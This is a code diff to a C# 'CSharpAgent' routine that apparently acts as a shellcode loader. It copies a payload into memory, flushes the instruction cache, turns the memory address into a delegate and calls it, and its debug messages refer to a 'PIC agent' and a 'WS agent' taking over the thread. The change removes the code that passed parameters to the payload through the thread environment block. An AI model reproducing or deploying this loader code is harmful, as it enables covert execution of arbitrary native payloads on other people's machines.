@@ -61,19 +61,8 @@ namespace CSharpAgent
             if (isArm64)
                k32.FlushInstructionCache(new IntPtr(-1), pMemory, (UIntPtr)bytes.Length);
 
-            IntPtr parametersMemory = Marshal.AllocHGlobal(Marshal.SizeOf(typeof(Parameters)));
-            Parameters parameters = new Parameters
-            {
-                InjectorVersion = uint.MaxValue,
-                InjectorCompilationType = 100
-            };
-            Marshal.StructureToPtr(parameters, parametersMemory, false);
-
-            int offset = (IntPtr.Size == 8) ? 0x50 : 0x28;
-            Marshal.WriteIntPtr(tebAddress, offset, parametersMemory);
 #if DEBUG
-            Diag.Show("[inj 7] staged", "payload copied, parameters written to TEB+" +
-                offset.ToString("X") + " (" + Diag.Hex(parametersMemory) + ") — handoff ready");
+            Diag.Show("[inj 7] staged", "payload copied — handoff ready");
 #endif
 
             var entry = (EntryDelegate)Marshal.GetDelegateForFunctionPointer(pMemory, typeof(EntryDelegate));
@@ -82,12 +71,11 @@ namespace CSharpAgent
                 " — this thread is the WS agent's from now on; if the process VANISHES after " +
                 "this line, the payload crashed natively (no managed catch can fire)");
 #endif
-            entry(uint.MaxValue);
+            entry();
 #if DEBUG
             Diag.Show("[inj 9] entry RETURNED", "unexpected — the PIC agent returned immediately " +
                 "(early bail on this box?); the reply reports status 0 anyway");
 #endif
-            Marshal.FreeHGlobal(parametersMemory);
         }
     }
 }
